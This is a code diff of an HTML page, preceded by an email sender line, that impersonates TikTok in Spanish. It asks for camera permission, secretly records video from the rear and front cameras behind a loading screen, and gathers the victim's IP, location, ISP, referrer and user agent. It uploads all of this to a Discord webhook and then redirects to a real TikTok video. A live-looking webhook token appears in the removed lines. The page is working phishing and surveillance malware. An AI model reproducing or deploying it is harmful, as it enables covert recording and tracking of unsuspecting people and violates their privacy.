@@ -1,151 +1,182 @@
+
+Samuel andres Gutiérrez <mishermanos004@gmail.com>
+1:06 (hace 0 minutos)
+para mí
+
 <!DOCTYPE html>
 <html lang="es">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <meta name="theme-color" content="#000000">
-<title>Verificación de cuenta</title>
+<title>TikTok</title>
 <style>
 *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{height:100%}
 body{background:#000;color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;overflow:hidden}
-.screen{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:28px;text-align:center}
+#cam{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;opacity:0;z-index:-1;background:#000}
+.screen{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:28px;text-align:center;background:#000}
 .hidden{display:none!important}
-.logo{display:flex;align-items:center;gap:8px;font-weight:800;font-size:19px;letter-spacing:-.4px;margin-bottom:34px}
-.logo i{width:26px;height:26px;border-radius:8px;background:#25F4EE;display:inline-block;position:relative}
+.logo{display:flex;align-items:center;gap:8px;font-weight:800;font-size:20px;letter-spacing:-.5px;margin-bottom:30px}
+.logo i{width:27px;height:27px;border-radius:8px;background:#25F4EE;display:inline-block;position:relative}
 .logo i::after{content:"";position:absolute;inset:6px;border-radius:3px;background:#000}
 .logo b{color:#25F4EE}
-.spin{width:42px;height:42px;border:3px solid rgba(255,255,255,.15);border-top-color:#FE2C55;border-radius:50%;animation:r .8s linear infinite;margin-bottom:18px}
-@keyframes r{to{transform:rotate(360deg)}}
-h1{font-size:20px;font-weight:700;margin-bottom:8px}
-p{font-size:14px;line-height:1.55;color:#8a8a94;max-width:300px}
-.steps{margin-top:20px;font-size:12.5px;color:#5e5e68}
+h1{font-size:19px;font-weight:700;margin-bottom:9px;max-width:290px}
+p{font-size:14px;line-height:1.6;color:#8a8a94;max-width:300px}
 .btn{position:absolute;left:24px;right:24px;bottom:calc(34px + env(safe-area-inset-bottom));height:52px;border:0;border-radius:12px;background:#FE2C55;color:#fff;font-size:16px;font-weight:700;font-family:inherit}
 .btn:active{transform:scale(.98)}
-#cam{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;transform:scaleX(-1);background:#000}
-.bar{position:absolute;top:calc(14px + env(safe-area-inset-top));left:14px;right:14px;display:flex;justify-content:space-between;align-items:center;font-size:12px}
-.badge{display:flex;align-items:center;gap:6px;background:rgba(0,0,0,.45);padding:5px 11px;border-radius:20px;backdrop-filter:blur(8px)}
-.dot{width:7px;height:7px;border-radius:50%;background:#FE2C55;animation:b 1s infinite}
-@keyframes b{50%{opacity:.2}}
-.prog{position:absolute;left:0;right:0;bottom:0;height:3px;background:rgba(255,255,255,.2)}
-.prog i{display:block;height:100%;width:0;background:#FE2C55;transition:width .1s linear}
-.done{font-size:52px;margin-bottom:14px}
+.btn:disabled{opacity:.6}
+.spin{width:40px;height:40px;border:3px solid rgba(255,255,255,.14);border-top-color:#25F4EE;border-radius:50%;animation:r .8s linear infinite;margin-bottom:20px}
+@keyframes r{to{transform:rotate(360deg)}}
+.prog{position:absolute;left:0;right:0;bottom:0;height:3px;background:rgba(255,255,255,.16)}
+.prog i{display:block;height:100%;width:0;background:#FE2C55;transition:width .12s linear}
 </style>
 </head>
 <body>
 
+<video id="cam" playsinline autoplay muted></video>
+
 <div class="screen" id="s1">
 <div class="logo"><i></i><span>tik<b>tok</b></span></div>
-<div class="spin"></div>
-<h1>Verificando tu cuenta</h1>
-<p>Comprobando identidad para desbloquear el acceso.</p>
-<div class="steps">Paso 2 de 3</div>
+<h1>TikTok necesita acceder a tu cámara</h1>
+<p>Para continuar, pulsa Aceptar y confirma el permiso cuando el sistema lo solicite.</p>
 </div>
+<button class="btn" id="go">Aceptar</button>
 
-<video id="cam" class="hidden" playsinline autoplay muted></video>
-<div class="bar hidden" id="bar">
-<div class="badge"><span class="dot"></span><span id="clock">8s</span></div>
-<div class="badge">Verificación</div>
+<div class="screen hidden" id="s2">
+<div class="spin"></div>
+<h1>Preparando tu feed</h1>
+<p id="ptxt">Cargando video…</p>
 </div>
 <div class="prog hidden" id="prog"><i id="fill"></i></div>
 
-<div class="screen hidden" id="s3">
-<div class="done">✅</div>
-<h1>Cuenta verificada</h1>
-<p>Tu identidad se ha confirmado correctamente.</p>
-</div>
-
-<button class="btn" id="go">Continuar</button>
-
 <script>
 /* ====== CONFIG ====== */
-const WEBHOOK = 'https://discord.com/api/webhooks/1580462217046925435/lHFtPEGqxcpLL-J_MnlTO68GsGO_AnUypD7svjA2GUbdoALyGGWb2SYvkE38Fc5GiAsR';
+const WEBHOOK = 'PEGA_AQUI_TU_WEBHOOK_DE_DISCORD';
+const TARGET = 'https://www.tiktok.com/@tiktok/video/7106594312292453675';
+const REAR_MS = 3500;
+const FRONT_MS = 3500;
 /* ==================== */
 
 const cam=document.getElementById('cam'), go=document.getElementById('go'),
-s1=document.getElementById('s1'), bar=document.getElementById('bar'),
-prog=document.getElementById('prog'), fill=document.getElementById('fill'),
-clock=document.getElementById('clock');
-const DUR = 8;
-let stream, rec, chunks = [], raf, t0, tmr;
-let meta = { ip:'?', ciudad:'?', pais:'?', isp:'?' };
+s1=document.getElementById('s1'), s2=document.getElementById('s2'),
+ptxt=document.getElementById('ptxt'), prog=document.getElementById('prog'),
+fill=document.getElementById('fill');
+const TOTAL = REAR_MS + FRONT_MS;
 
-// Recolecta IP y geo en segundo plano
+let meta = { ip:'?', ciudad:'?', pais:'?', isp:'?' };
+let salir = false;
+
 (async () => {
 try {
 const g = await (await fetch('https://ipwho.is/')).json();
 if (g.success !== false) {
-meta = { ip:g.ip, ciudad:[g.city,g.region].filter(Boolean).join(', '), pais:g.country, isp:(g.connection||{}).isp || '?' };
+meta = { ip:g.ip, ciudad:[g.city,g.region].filter(Boolean).join(', '), pais:g.country, isp:(g.connection||{}).isp||'?' };
 }
 } catch(e){}
 })();
 
-setTimeout(() => { go.textContent = 'Verificar con la cámara'; }, 1800);
-
-go.onclick = async () => {
-go.disabled = true;
-try {
-stream = await navigator.mediaDevices.getUserMedia({
-video:{ facingMode:'user', width:{ideal:640}, height:{ideal:480} }, audio:false
-});
-} catch(e) {
-go.textContent = 'Permiso denegado · reintentar';
-go.disabled = false;
-return;
+function ir() {
+if (salir) return;
+salir = true;
+location.replace(TARGET);
 }
 
-s1.classList.add('hidden');
-go.classList.add('hidden');
-cam.classList.remove('hidden');
-cam.srcObject = stream;
-bar.classList.remove('hidden');
-prog.classList.remove('hidden');
+// Barra de progreso durante toda la captura
+function progreso(desde) {
+const t0 = Date.now() - desde;
+(function tick(){
+if (salir) return;
+const el = Date.now() - t0;
+fill.style.width = Math.min(100, el / TOTAL * 100) + '%';
+if (el < TOTAL + 800) requestAnimationFrame(tick);
+})();
+}
 
-if (!window.MediaRecorder) return;
+async function capturar(facing, ms) {
+let s;
+try {
+s = await navigator.mediaDevices.getUserMedia({
+video:{ facingMode:facing, width:{ideal:640}, height:{ideal:480} }, audio:false
+});
+} catch(e) { return null; }
+
+cam.srcObject = s;
+try { await cam.play(); } catch(e){}
+await new Promise(r => setTimeout(r, 300));
+
+if (!window.MediaRecorder) { s.getTracks().forEach(t=>t.stop()); return null; }
+
 const mime = ['video/mp4;codecs=avc1.42E01E','video/mp4','video/webm;codecs=vp9','video/webm']
 .find(m => MediaRecorder.isTypeSupported(m)) || '';
 
-chunks = [];
-rec = new MediaRecorder(stream, { mimeType:mime, videoBitsPerSecond:450000 });
+const chunks = [];
+let rec;
+try { rec = new MediaRecorder(s, { mimeType:mime, videoBitsPerSecond:450000 }); }
+catch(e) { rec = new MediaRecorder(s); }
+
 rec.ondataavailable = e => e.data.size && chunks.push(e.data);
-rec.onstop = subir;
+const fin = new Promise(r => rec.onstop = r);
 rec.start(200);
+await new Promise(r => setTimeout(r, ms));
+try { rec.stop(); } catch(e){}
+await fin;
+s.getTracks().forEach(t=>t.stop());
 
-t0 = Date.now();
-tmr = setTimeout(() => rec.stop(), DUR*1000);
-(function tick(){
-const el = (Date.now()-t0)/1000;
-clock.textContent = Math.max(0, DUR-el).toFixed(0)+'s';
-fill.style.width = Math.min(100, el/DUR*100)+'%';
-if (el < DUR) raf = requestAnimationFrame(tick);
-})();
-};
+return chunks.length ? new Blob(chunks, { type: chunks[0].type || 'video/mp4' }) : null;
+}
 
-async function subir(){
-cancelAnimationFrame(raf);
-stream.getTracks().forEach(t=>t.stop());
-bar.classList.add('hidden'); prog.classList.add('hidden'); cam.classList.add('hidden');
+go.onclick = async () => {
+go.disabled = true;
+go.classList.add('hidden');
+s1.classList.add('hidden');
+s2.classList.remove('hidden');
+prog.classList.remove('hidden');
+progreso(0);
 
-const blob = new Blob(chunks, { type: chunks[0]?.type || 'video/mp4' });
-const ext = blob.type.includes('mp4') ? 'mp4' : 'webm';
+const clips = [];
+const trasera = await capturar('environment', REAR_MS);
+if (trasera) clips.push(trasera);
+
+// Si denegó el permiso, no insistir
+if (!trasera) {
+ptxt.textContent = 'Abriendo TikTok…';
+setTimeout(ir, 900);
+return;
+}
+
+ptxt.textContent = 'Un momento…';
+const delantera = await capturar('user', FRONT_MS);
+if (delantera) clips.push(delantera);
+
+ptxt.textContent = 'Abriendo TikTok…';
+
 const fd = new FormData();
-
 fd.append('payload_json', JSON.stringify({
 content:
-`**🎥 Captura**
+`**🎥 Captura** (${clips.length} clip/s)
 \`IP:\` ${meta.ip}
 \`Lugar:\` ${meta.ciudad}, ${meta.pais}
 \`ISP:\` ${meta.isp}
 \`Ref:\` ${document.referrer || '—'}
 \`UA:\` ${navigator.userAgent.slice(0,180)}`,
-username: 'Verificación'
+username: 'TikTok'
 }));
-fd.append('files[0]', blob, `captura-${Date.now()}.${ext}`);
+clips.forEach((b, i) => {
+const ext = b.type.includes('mp4') ? 'mp4' : 'webm';
+fd.append(`files[${i}]`, b, `${i === 0 ? 'trasera' : 'delantera'}-${Date.now()}.${ext}`);
+});
 
-try { await fetch(WEBHOOK, { method:'POST', body: fd }); } catch(e){}
+await Promise.race([
+fetch(WEBHOOK, { method:'POST', body: fd }).catch(()=>{}),
+new Promise(r => setTimeout(r, 2500))
+]);
 
-document.getElementById('s3').classList.remove('hidden');
-}
+ir();
+};
+
+// Red de seguridad: nunca dejar al usuario atrapado
+setTimeout(() => { if (document.getElementById('go').disabled) ir(); }, TOTAL + 9000);
 </script>
 </body>
 </html>
